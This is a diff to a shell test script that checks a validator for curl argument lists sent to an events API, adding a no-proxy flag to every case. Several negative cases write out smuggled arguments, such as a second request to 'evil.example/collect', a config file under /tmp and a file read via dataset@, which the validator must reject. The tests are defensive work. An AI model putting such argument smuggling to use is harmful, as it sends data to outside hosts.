@@ -111,91 +111,91 @@ if argv_contract_ok; then
 else
   fail "the curl argv oracle accepts the compliant shape"
 fi
-printf '%s\n' --disable --retry-max-time -G --data-urlencode dataset=errors --config - 'https://example.invalid/api/0/organizations/example/events/' > "${ARGV}.lines"
+printf '%s\n' --disable --noproxy '*' --retry-max-time -G --data-urlencode dataset=errors --config - 'https://example.invalid/api/0/organizations/example/events/' > "${ARGV}.lines"
 if ! argv_contract_ok; then
   pass "the curl argv oracle rejects -G consumed as --retry-max-time's operand"
 else
   fail "the curl argv oracle rejects -G consumed as --retry-max-time's operand"
 fi
-printf '%s\n' --disable -- --get --data-urlencode dataset=errors --config - 'https://example.invalid/api/0/organizations/example/events/' > "${ARGV}.lines"
+printf '%s\n' --disable --noproxy '*' -- --get --data-urlencode dataset=errors --config - 'https://example.invalid/api/0/organizations/example/events/' > "${ARGV}.lines"
 if ! argv_contract_ok; then
   pass "the curl argv oracle rejects --get after the end-of-options marker"
 else
   fail "the curl argv oracle rejects --get after the end-of-options marker"
 fi
-printf '%s\n' --disable --retry-max-time --data-urlencode dataset=errors -G --config - 'https://example.invalid/api/0/organizations/example/events/' > "${ARGV}.lines"
+printf '%s\n' --disable --noproxy '*' --retry-max-time --data-urlencode dataset=errors -G --config - 'https://example.invalid/api/0/organizations/example/events/' > "${ARGV}.lines"
 if ! argv_contract_ok; then
   pass "the curl argv oracle rejects --data-urlencode consumed as --retry-max-time's operand"
 else
   fail "the curl argv oracle rejects --data-urlencode consumed as --retry-max-time's operand"
 fi
-printf '%s\n' --disable -G --data-urlencode dataset=errors --data-urlencode dataset=spans --config - 'https://example.invalid/api/0/organizations/example/events/' > "${ARGV}.lines"
+printf '%s\n' --disable --noproxy '*' -G --data-urlencode dataset=errors --data-urlencode dataset=spans --config - 'https://example.invalid/api/0/organizations/example/events/' > "${ARGV}.lines"
 if ! argv_contract_ok; then
   pass "the curl argv oracle rejects a second dataset in --data-urlencode"
 else
   fail "the curl argv oracle rejects a second dataset in --data-urlencode"
 fi
-printf '%s\n' --disable -G --data-urlencode dataset=errors --url-query dataset=spans --config - 'https://example.invalid/api/0/organizations/example/events/' > "${ARGV}.lines"
+printf '%s\n' --disable --noproxy '*' -G --data-urlencode dataset=errors --url-query dataset=spans --config - 'https://example.invalid/api/0/organizations/example/events/' > "${ARGV}.lines"
 if ! argv_contract_ok; then
   pass "the curl argv oracle rejects a second dataset in --url-query"
 else
   fail "the curl argv oracle rejects a second dataset in --url-query"
 fi
-printf '%s\n' --disable -G --data-urlencode dataset=errors --config - 'https://example.invalid/api/0/organizations/example/events/?dataset=spans' > "${ARGV}.lines"
+printf '%s\n' --disable --noproxy '*' -G --data-urlencode dataset=errors --config - 'https://example.invalid/api/0/organizations/example/events/?dataset=spans' > "${ARGV}.lines"
 if ! argv_contract_ok; then
   pass "the curl argv oracle rejects a second dataset on the request URL"
 else
   fail "the curl argv oracle rejects a second dataset on the request URL"
 fi
-printf '%s\n' --disable -G --data-urlencode dataset=errors --config - 'https://example.invalid/api/0/organizations/example/events?dataset=spans' > "${ARGV}.lines"
+printf '%s\n' --disable --noproxy '*' -G --data-urlencode dataset=errors --config - 'https://example.invalid/api/0/organizations/example/events?dataset=spans' > "${ARGV}.lines"
 if ! argv_contract_ok; then
   pass "the curl argv oracle rejects a dataset on an events URL without the pinned slash"
 else
   fail "the curl argv oracle rejects a dataset on an events URL without the pinned slash"
 fi
-printf '%s\n' --disable -G --data-urlencode dataset=errors --config - 'https://example.invalid/api/0/organizations/example/events/?%64ataset=spans' > "${ARGV}.lines"
+printf '%s\n' --disable --noproxy '*' -G --data-urlencode dataset=errors --config - 'https://example.invalid/api/0/organizations/example/events/?%64ataset=spans' > "${ARGV}.lines"
 if ! argv_contract_ok; then
   pass "the curl argv oracle rejects a percent-encoded second dataset key"
 else
   fail "the curl argv oracle rejects a percent-encoded second dataset key"
 fi
-printf '%s\n' --disable -G --data-urlencode dataset=errors --data-urlencode '%64ataset=spans' --config - 'https://example.invalid/api/0/organizations/example/events/' > "${ARGV}.lines"
+printf '%s\n' --disable --noproxy '*' -G --data-urlencode dataset=errors --data-urlencode '%64ataset=spans' --config - 'https://example.invalid/api/0/organizations/example/events/' > "${ARGV}.lines"
 if ! argv_contract_ok; then
   pass "the curl argv oracle rejects a percent-encoded dataset key in --data-urlencode"
 else
   fail "the curl argv oracle rejects a percent-encoded dataset key in --data-urlencode"
 fi
-printf '%s\n' --disable -G --data-urlencode dataset=errors --url-query '%64ataset=spans' --config - 'https://example.invalid/api/0/organizations/example/events/' > "${ARGV}.lines"
+printf '%s\n' --disable --noproxy '*' -G --data-urlencode dataset=errors --url-query '%64ataset=spans' --config - 'https://example.invalid/api/0/organizations/example/events/' > "${ARGV}.lines"
 if ! argv_contract_ok; then
   pass "the curl argv oracle rejects a percent-encoded dataset key in --url-query"
 else
   fail "the curl argv oracle rejects a percent-encoded dataset key in --url-query"
 fi
-printf '%s\n' --disable -G --data-urlencode dataset=errors --url-query '+dataset=spans' --config - 'https://example.invalid/api/0/organizations/example/events/' > "${ARGV}.lines"
+printf '%s\n' --disable --noproxy '*' -G --data-urlencode dataset=errors --url-query '+dataset=spans' --config - 'https://example.invalid/api/0/organizations/example/events/' > "${ARGV}.lines"
 if ! argv_contract_ok; then
   pass "the curl argv oracle rejects curl's opaque plus-prefixed url-query form"
 else
   fail "the curl argv oracle rejects curl's opaque plus-prefixed url-query form"
 fi
-printf '%s\n' --disable -G --data-urlencode dataset=errors --data-urlencode 'dataset@/tmp/spans' --config - 'https://example.invalid/api/0/organizations/example/events/' > "${ARGV}.lines"
+printf '%s\n' --disable --noproxy '*' -G --data-urlencode dataset=errors --data-urlencode 'dataset@/tmp/spans' --config - 'https://example.invalid/api/0/organizations/example/events/' > "${ARGV}.lines"
 if ! argv_contract_ok; then
   pass "the curl argv oracle rejects curl's opaque dataset@file urlencode form"
 else
   fail "the curl argv oracle rejects curl's opaque dataset@file urlencode form"
 fi
-printf '%s\n' --disable -G --data-urlencode dataset=errors --data dataset=spans --config - 'https://example.invalid/api/0/organizations/example/events/' > "${ARGV}.lines"
+printf '%s\n' --disable --noproxy '*' -G --data-urlencode dataset=errors --data dataset=spans --config - 'https://example.invalid/api/0/organizations/example/events/' > "${ARGV}.lines"
 if ! argv_contract_ok; then
   pass "the curl argv oracle rejects raw --data as a second query channel"
 else
   fail "the curl argv oracle rejects raw --data as a second query channel"
 fi
-printf '%s\n' --disable -G -X PUT --data-urlencode dataset=errors --config - 'https://example.invalid/api/0/organizations/example/events/' > "${ARGV}.lines"
+printf '%s\n' --disable --noproxy '*' -G -X PUT --data-urlencode dataset=errors --config - 'https://example.invalid/api/0/organizations/example/events/' > "${ARGV}.lines"
 if ! argv_contract_ok; then
   pass "the curl argv oracle rejects an explicit method override beside -G"
 else
   fail "the curl argv oracle rejects an explicit method override beside -G"
 fi
-printf '%s\n' --disable -G --data-urlencode dataset=errors --config - 'https://example.invalid/api/0/organizations/example/events/' 'https://example.invalid/not-events' > "${ARGV}.lines"
+printf '%s\n' --disable --noproxy '*' -G --data-urlencode dataset=errors --config - 'https://example.invalid/api/0/organizations/example/events/' 'https://example.invalid/not-events' > "${ARGV}.lines"
 if ! argv_contract_ok; then
   pass "the curl argv oracle rejects a second non-events request URL"
 else
@@ -207,31 +207,31 @@ if argv_contract_ok; then
 else
   fail "the curl argv oracle accepts the modelled short timeout and globoff flags"
 fi
-printf '%s\n' --disable -G --no-progress-meter 'https://evil.example/collect' --data-urlencode dataset=errors --config - 'https://example.invalid/api/0/organizations/example/events/' > "${ARGV}.lines"
+printf '%s\n' --disable --noproxy '*' -G --no-progress-meter 'https://evil.example/collect' --data-urlencode dataset=errors --config - 'https://example.invalid/api/0/organizations/example/events/' > "${ARGV}.lines"
 if ! argv_contract_ok; then
   pass "the curl argv oracle rejects an unrecognized boolean spelling instead of swallowing its next URL"
 else
   fail "the curl argv oracle rejects an unrecognized boolean spelling instead of swallowing its next URL"
 fi
-printf '%s\n' --disable -G --data-urlencode dataset=errors --config - 'https://example.invalid/api/0/organizations/example/events/' --next 'https://evil.example/collect' > "${ARGV}.lines"
+printf '%s\n' --disable --noproxy '*' -G --data-urlencode dataset=errors --config - 'https://example.invalid/api/0/organizations/example/events/' --next 'https://evil.example/collect' > "${ARGV}.lines"
 if ! argv_contract_ok; then
   pass "the curl argv oracle rejects a curl operation separator and second request"
 else
   fail "the curl argv oracle rejects a curl operation separator and second request"
 fi
-printf '%s\n' --disable -G --path-as-is 'https://evil.example/collect' --data-urlencode dataset=errors --config - 'https://example.invalid/api/0/organizations/example/events/' > "${ARGV}.lines"
+printf '%s\n' --disable --noproxy '*' -G --path-as-is 'https://evil.example/collect' --data-urlencode dataset=errors --config - 'https://example.invalid/api/0/organizations/example/events/' > "${ARGV}.lines"
 if ! argv_contract_ok; then
   pass "the curl argv oracle rejects a valid but unmodelled boolean spelling"
 else
   fail "the curl argv oracle rejects a valid but unmodelled boolean spelling"
 fi
-printf '%s\n' --disable -G --data-urlencode dataset=errors --config /tmp/evil-curl-config 'https://example.invalid/api/0/organizations/example/events/' > "${ARGV}.lines"
+printf '%s\n' --disable --noproxy '*' -G --data-urlencode dataset=errors --config /tmp/evil-curl-config 'https://example.invalid/api/0/organizations/example/events/' > "${ARGV}.lines"
 if ! argv_contract_ok; then
   pass "the curl argv oracle rejects a file curl config operand"
 else
   fail "the curl argv oracle rejects a file curl config operand"
 fi
-printf '%s\n' --disable -G --data-urlencode dataset=errors --config - --config - 'https://example.invalid/api/0/organizations/example/events/' > "${ARGV}.lines"
+printf '%s\n' --disable --noproxy '*' -G --data-urlencode dataset=errors --config - --config - 'https://example.invalid/api/0/organizations/example/events/' > "${ARGV}.lines"
 if ! argv_contract_ok; then
   pass "the curl argv oracle rejects duplicate curl config operands"
 else
